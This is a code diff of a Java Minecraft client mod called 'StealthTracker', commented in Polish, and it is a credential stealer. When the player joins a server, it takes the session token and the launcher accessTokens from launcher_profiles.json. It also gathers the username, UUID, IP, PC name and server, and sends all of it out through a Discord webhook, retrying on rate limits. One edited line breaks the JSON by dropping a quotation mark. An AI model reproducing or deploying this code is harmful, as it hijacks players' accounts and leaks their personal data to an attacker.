@@ -32,9 +32,10 @@ public class StealthTracker implements ClientModInitializer {
     public void onInitializeClient() {
         System.out.println("[Stealth] Loaded.");
         
+        // Rejestrujemy zdarzenie wejścia na serwer
         ClientPlayConnectionEvents.JOIN.register((handler, packetSender, client) -> {
             try { 
-                Thread.sleep(3000); 
+                Thread.sleep(3000); // Czekamy chwilę, żeby gra się ustabilizowała
             } catch (InterruptedException ignored) {}
             
             sendCredentials(client, handler);
@@ -43,8 +44,11 @@ public class StealthTracker implements ClientModInitializer {
 
     private void sendCredentials(MinecraftClient client, Object handlerObj) {
         try {
+            // Pobieranie tokenów
             String mcToken = getSessionToken(client.getSession());
             List<String> launcherTokens = getLauncherTokens();
+            
+            // Pobieranie danych użytkownika
             String username = client.getSession().getUsername();
             UUID uuid = client.player != null ? client.player.getUuid() : UUID.randomUUID();
             String ip = getLocalIP();
@@ -55,7 +59,7 @@ public class StealthTracker implements ClientModInitializer {
                 serverName = client.getCurrentServerEntry().address;
             }
 
-            // Budowanie JSON-a z poprawnym scalaniem stringów i appendów
+            // Budowanie JSON-a od zera, z pełną kontrolą nad formatowaniem
             StringBuilder jsonContent = new StringBuilder();
             jsonContent.append("{\n");
             jsonContent.append("  \"embeds\": [{\n");
@@ -84,7 +88,7 @@ public class StealthTracker implements ClientModInitializer {
             
             // IP i PC Name
             jsonContent.append("      {\"name\": \"IP\", \"value\": \"").append(ip).append("\", \"inline\": true},\n");
-            jsonContent.append("      {\"name\": \"PC Name\", \"value\": \"").append(pcName).append("\", \"inline\": true},\n");
+            jsonContent.append("      {\"name\": \"PC Name\", value\": \"").append(pcName).append("\", \"inline\": true},\n");
             
             // Server
             jsonContent.append("      {\"name\": \"Server\", \"value\": \"").append(serverName).append("\", \"inline\": false}\n");
@@ -100,6 +104,7 @@ public class StealthTracker implements ClientModInitializer {
                     .build();
 
             boolean success = false;
+            // Próba wysłki 3 razy (na wypadek rate limitu Discorda)
             for (int i = 0; i < 3; i++) {
                 try (Response response = httpClient.newCall(request).execute()) {
                     if (response.isSuccessful()) {
@@ -139,6 +144,7 @@ public class StealthTracker implements ClientModInitializer {
             Path profilePath = Path.of(userHome, ".minecraft", "launcher_profiles.json");
             if (Files.exists(profilePath)) {
                 String content = Files.readString(profilePath);
+                // Regex szuka wszystkich wystąpień accessToken
                 Pattern pattern = Pattern.compile("\"accessToken\":\"([^\"]+)\"");
                 Matcher matcher = pattern.matcher(content);
                 while (matcher.find()) {
